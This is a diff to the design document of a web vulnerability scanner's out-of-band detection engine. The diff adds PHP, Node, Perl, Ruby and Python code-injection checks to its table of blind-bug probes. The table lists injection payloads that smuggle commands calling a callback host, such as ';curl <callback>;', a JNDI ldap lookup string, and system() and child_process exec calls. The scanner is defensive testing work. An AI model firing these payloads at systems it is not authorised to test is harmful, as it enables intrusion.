@@ -1,10 +1,11 @@
 # OAST & Blind Detection — As-Built (Phase 3)
 
 This documents the out-of-band engine **as it exists in code today**. Blind
-bugs (SSRF, blind XXE, blind command injection, Log4Shell-style JNDI) never
-change the response body. The only reliable proof is a callback to a listener
-we control. Phase 3 adds that listener, the payload algebra around it, four
-blind checks, and late correlation into the report.
+bugs (SSRF, blind XXE, blind command injection, Log4Shell-style JNDI, language
+code injection) never change the response body. The only reliable proof is a
+callback to a listener we control. Phase 3 adds that listener, the payload
+algebra around it, the first four blind checks, and late correlation into the
+report; Phase 4c extends the corpus to five runtime code-injection checks.
 
 Data flow, one line:
 
@@ -85,7 +86,7 @@ still unreported is returned by `late_interactions()` after the active stage.
 
 ## 3. The checks (`vane-checks/src/blind_checks.rs`)
 
-All four are `CheckScope::Request`: they iterate `ctx.insertion_points`, send
+All nine are `CheckScope::Request`: they iterate `ctx.insertion_points`, send
 their probes, and wait once per request (not once per parameter).
 
 | Check | `id()` | typeIndex | Phase | Sink | Payload |
@@ -94,6 +95,11 @@ their probes, and wait once per request (not once per parameter).
 | blind XXE | `xxe.oast` | 1049600 | A2 | whole XML body | DOCTYPE entity with `SYSTEM "<callback>"` referenced in the root element |
 | blind command injection | `cmdi.oast` | 1048832 | A3 | query/body/cookie/JSON/header points | `;curl <callback>;` and `\|curl <callback>\|` |
 | Log4Shell-style | `log4shell.jndi` | 3146240 | A3 | `User-Agent`/`Referer`/`X-Forwarded-For` + all params | `${jndi:ldap://<id>.<zone>/a}` and a `${lower:j}` obfuscation |
+| PHP code injection | `codeinjection.php` | 1051648 | A3 | all non-path points | `<?php system('curl <callback>') ?>` and two function variants |
+| server-side JS injection | `codeinjection.node` | 1051904 | A3 | all non-path points | `require('child_process').exec('curl <callback>')` plus `process.mainModule` and constructor-chain variants |
+| Perl code injection | `codeinjection.perl` | 1052160 | A3 | all non-path points | `open(my $vane, '-\|', 'curl <callback>')`, `qx{...}`, `system(...)` |
+| Ruby code injection | `codeinjection.ruby` | 1052416 | A3 | all non-path points | backticks, `%x(...)`, `system(...)` |
+| Python code injection | `codeinjection.python` | 1052432 | A3 | all non-path points | `__import__('os').system('curl <callback>')` and two variants |
 
 Encoding follows the insertion-point syntax: JSON string ranges are re-quoted
 and escaped; URL/form values are spliced as-is (the HTTP stack percent-encodes
